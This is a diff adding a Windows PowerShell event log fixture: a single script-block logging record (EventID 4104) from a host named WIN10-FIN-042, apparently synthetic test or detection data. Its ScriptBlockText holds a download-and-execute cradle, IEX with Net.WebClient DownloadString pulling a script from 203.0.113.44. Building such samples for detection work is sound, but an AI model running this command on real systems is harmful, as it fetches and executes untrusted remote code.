@@ -1,0 +1,21 @@
+<?xml version="1.0" encoding="utf-8"?>
+<Events>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-PowerShell"/>
+      <EventID>4104</EventID>
+      <Level>3</Level>
+      <TimeCreated SystemTime="2026-07-21T22:21:00.0000000Z"/>
+      <Channel>Microsoft-Windows-PowerShell/Operational</Channel>
+      <Computer>WIN10-FIN-042</Computer>
+      <Security UserID="S-1-5-21-111-222-333-1104"/>
+      <EventRecordID>77001</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="MessageNumber">1</Data>
+      <Data Name="MessageTotal">1</Data>
+      <Data Name="ScriptBlockText">IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.44/a.ps1')</Data>
+      <Data Name="ScriptBlockId">e1b2c3d4-0000-0000-0000-000000000001</Data>
+    </EventData>
+  </Event>
+</Events>
